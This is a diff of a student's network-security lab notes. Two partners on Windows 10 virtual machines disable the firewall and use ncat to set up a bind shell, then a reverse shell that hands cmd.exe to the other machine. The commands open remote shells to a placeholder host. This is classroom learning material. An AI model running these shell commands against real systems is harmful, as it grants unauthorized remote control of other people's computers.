@@ -1,5 +1,48 @@
-In this lab we had two partners, called "A" and "B". Both A and B disabled their firewalls on Windows 10 and made notes of each other's IP addresses, making sure the virtual machines were set to WAN. After we finished testing out the capabilities of this, we had B set their firewall back to normal and the virtual machine back to LAN to continue the THIS SUMMARY IS ASS
-1.
-2.
-3.
+**Summary**: Disabled Windows 10 firewall, used ncat cmd.exe and made a listener on a PC so anyone who connects to it gets access to cmd. 
+Next, (with victim's firewall on) opened a file that allowed someone else to connect to the PC.
+
+# Part 1:
+
+**Preparation**:
+
+Two people: 1 & 2 
+
+Each person must change the Network Adapter on their Windows 10 Virtual Machine to “NETSEC-WAN”
+
+You may have to run:  ipconfig /release ; ipconfig/renew
+
+You should have an IP address in the 10.0.16.XXX range
+
+Download nmap on your Windows 10 Virtual Machine:  https://nmap.org/dist/nmap-7.93-setup.exe
+
+**Steps**: 
+
+Person 1: ncat -l 8001 -e cmd.exe -v
+
+Person 2: ncat X.X.X.X 8001
+
+# Part 2:
+
+**Preparation**: 
+
+Person 1, change your Windows 10 Network Adapater and set it back to your *LAN* segment.
+
+Person 1 enable your Windows 10 firewall.
+
+Person 2, keep your Windows 10 Network Adapater on the NETSEC-WAN segment.
+
+**Steps**:
+
+Person 2:  ncat -l 8080 -vv
+
+Person 1: ncat -vv X.X.X.X 8080 -e cmd.exe
+
+Person 2 should have control over Person 1's computer. 
+
+
+
+
+
+
+
 
